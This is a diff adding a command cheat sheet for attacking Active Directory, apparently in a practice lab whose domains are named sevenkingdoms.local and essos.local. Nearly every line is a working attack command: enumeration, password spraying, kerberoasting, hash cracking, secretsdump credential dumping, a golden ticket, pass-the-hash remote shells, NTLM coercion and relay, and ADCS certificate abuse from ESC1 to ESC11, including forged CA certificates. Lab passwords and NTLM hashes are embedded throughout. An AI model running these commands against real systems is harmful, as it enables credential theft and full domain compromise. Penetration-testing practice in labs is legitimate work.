@@ -1,0 +1,132 @@
+smb null session: 
+rpcclient -U "" -N 10.30.10.181
+enumdomusers
+enumdomgroups
+queryuser username
+
+ldap enumeration: 
+nxc ldap 10.30.10.181 --users
+nxc ldap 10.30.10.181 -u samwell.tarly -p Heartsbane -d 10.30.10.180 --users
+nxc ldap 10.30.10.181 -u samwell.tarly -p Heartsbane --kerberoasting kerberoasting1.txt
+nxc ldap 10.30.10.181 -u samwell.tarly -p Heartsbane --asreproast asreproast1.txt 
+nxc ldap 10.30.10.180 -u vagrant -p vagrant
+nxc ldap 10.30.10.180 -u samwell.tarly -p Heartsbane -d north.sevenkingdoms.local --users
+enum4linux 10.30.10.181
+
+password spray:
+nxc ldap 10.30.10.181 -u usernames.txt -p /usr/share/wordlists/rockyou.txt --continue-on-success --ignore-pw-decoding
+nxc ldap 10.30.10.181 -u all-users.txt -p all-users.txt --no-bruteforce --ignore-pw-decoding --continue-on-success
+
+cracking:
+hashcat -m 1000 -O -D 1 ntlmhash.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 13100 kerberoasting1.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 18200 asreproast1.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 5600 --force -a 0 responder.txt /usr/share/wordlists/rockyou.txt 
+hashcat -m 5600 --force -a 0 responder.txt /usr/share/wordlists/rockyou.txt --show
+
+hashdumping:
+impacket-secretsdump 'robb.stark:sexywolfy@10.30.10.181'
+impacket-secretsdump 'Administrator@10.30.10.180' -hashes aad3b435b51404eeaad3b435b51404ee:c66d72021a2d4744409969a581a1705e
+
+connect til db: 
+impacket-mssqlclient "north.sevenkingdoms.local/sql_svc:YouWillNotKerboroast1ngMeeeeee@10.30.10.182" -windows-au
+
+crack machine hex:
+echo "hex" | xxd -r -p | iconv -f UTF-16LE -t UTF-8
+
+certifictes:
+certipy-ad find -u administrator@north.sevenkingdoms.local -hashes aad3b435b51404eeaad3b435b51404ee:dbd13e1c4e338284ac4e9874f7de6ef4 -dc-ip 10.30.10.181 -target-ip 10.30.10.180 -vulnerable -enable -stdout
+
+certipy-ad req -u "vagrant@sevenkingdoms.local" -p "vagrant" -dc-ip "10.30.10.180" -target "10.30.10.180" -ca 'SEVENKINGDOMS-CA' -template 'ESC1' -upn 'Administrator@sevenkingdoms.local'
+
+openssl pkcs12 -in administrator.pfx -clcerts -nokeys -out administrator.pem
+openssl x509 -in administrator.pem -text -noout
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.30.10.180
+
+golden ticket:
+impacket-ticketer \
+-aesKey 1e247b85ec90bdb60f119587383598c290038ae9735f9718994d485654d41d86 \
+-domain-sid S-1-5-21-1333616869-4049224714-2025479118 \
+-domain north.sevenkingdoms.local \
+-extra-sid S-1-5-21-794573606-2438225338-731567261-519 \
+Administrator
+
+sudo ntpdate -u 10.30.10.180
+
+remote acces to windows:
+evil-winrm -i 10.30.10.181 -u Administrator -H dbd13e1c4e338284ac4e9874f7de6ef4
+
+crackmapexec:
+crackmapexec smb 10.30.10.180 -u Administrator -H dbd13e1c4e338284ac4e9874f7de6ef4 -d north.sevenkingdoms.local --shares
+
+responder network capture:
+sudo responder -I eth0
+
+coercer: 
+coercer coerce --target-ip 10.30.10.181 --listener-ip 10.30.10.251 -u samwell.tarly -p Heartsbane --filter-protocol-name "MS-EFSR" --filter-method-name "EfsRpcAddUsersToFile"
+
+ntlm relay:
+impacket-ntlmrelayx -smb2support -t http://10.30.10.185/certsrv --adcs --no-http-server --template DomainControllerAuthentication
+
+esc1:
+certipy-ad find -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -dc-ip 10.30.10.182  -vulnerable -enable
+
+certipy-ad req -u "khal.drogo" -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -dc-ip "10.30.10.182" -target "10.30.10.185" -ca 'ESSOS-CA' -template 'ESC1' -upn 'administrator@essos.local'
+
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.30.10.182
+
+impacket-secretsdump 'Administrator@10.30.10.182' -hashes aad3b435b51404eeaad3b435b51404ee:54296a48cd30259cc88095373cec24da
+
+esc2: 
+certipy-ad req -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -dc-ip "10.30.10.182" -target "10.30.10.185" -ca 'ESSOS-CA' -template 'ESC2'
+
+certipy-ad req -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -target "10.30.10.185" -template User -ca "ESSOS-CA" -on-behalf-of 'essos\administrator' -pfx khal.drogo.pfx
+
+reuse line 78 and 80
+
+esc3:
+certipy-ad req -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -target "10.30.10.185" -template ESC3-CRA -ca ESSOS-CA
+
+certipy-ad req -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -target "10.30.10.185" -template ESC3 -ca ESSOS-CA -on-behalf-of 'essos\administrator' -pfx khal.drogo.pfx
+
+esc4:
+certipy-ad find -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -dc-ip 10.30.10.182  -vulnerable -enable
+
+certipy-ad template -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -template ESC4 -write-default-configuration -dc-ip 10.30.10.182
+
+certipy-ad req -u "khal.drogo" -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -dc-ip "10.30.10.182" -target "10.30.10.185" -ca 'ESSOS-CA' -template 'ESC1' -upn 'administrator@essos.local'
+
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.30.10.182
+
+certipy-ad template -u khal.drogo -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -template ESC4 -write-configuration ESC4.json -dc-ip 10.30.10.182
+
+esc5:
+certipy-ad ca -backup -u 'khal.drogo' -hashes ':739120ebc4dd940310bc4bb5c9d37021' -ca 'ESSOS-CA' -target 10.30.10.185
+
+certipy-ad forge -ca-pfx ESSOS-CA.pfx -upn administrator@essos.local -crl 'ldap:///'
+
+certipy-ad auth -pfx administrator_forged.pfx -dc-ip 10.30.10.182 -ldap-shell
+
+esc6:
+certipy-ad req -u "khal.drogo@essos.local" -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -target 10.30.10.185 -template User -ca ESSOS-CA -upn administrator@essos.local -dc-ip 10.30.10.182
+
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.30.10.182
+
+esc8:
+certipy-ad relay -target http://10.30.10.185 -template 'DomainController'
+
+coercer coerce -t 10.30.10.181 -l 10.30.10.251 -u administrator@north.sevenkingdoms.local --hashes aad3b435b51404eeaad3b435b51404ee:dbd13e1c4e338284ac4e9874f7de6ef4 --filter-protocol-name "MS-EFSR" --filter-method-name "EfsRpcAddUsersToFile" 
+
+certipy-ad auth -pfx meereen.pfx -dc-ip 10.30.10.182
+
+impacket-secretsdump -hashes :"b444f660f89840e6315aa9be2a878550" "$DOMAIN"/"meereen$"@"10.30.10.182"
+
+esc9:
+certipy-ad req -u "khal.drogo" -hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 -dc-ip "10.30.10.182" -target "10.30.10.185" -ca 'ESSOS-CA' -template 'ESC9'
+
+esc11:
+impacket-ntlmrelayx -t rpc://10.30.10.185 -rpc-mode ICPR -icpr-ca-name ESSOS-CA -smb2support --template DomainController
+
+coercer coerce -t 10.30.10.182 -l 10.30.10.251 -u khal.drogo --hashes aad3b435b51404eeaad3b435b51404ee:739120ebc4dd940310bc4bb5c9d37021 --filter-protocol-name "MS-EFSR" --filter-method-name "EfsRpcAddUsersToFile" 
+
+certipy-ad auth -pfx MEEREEN.pfx -dc-ip 10.30.10.182 -ldap-shell
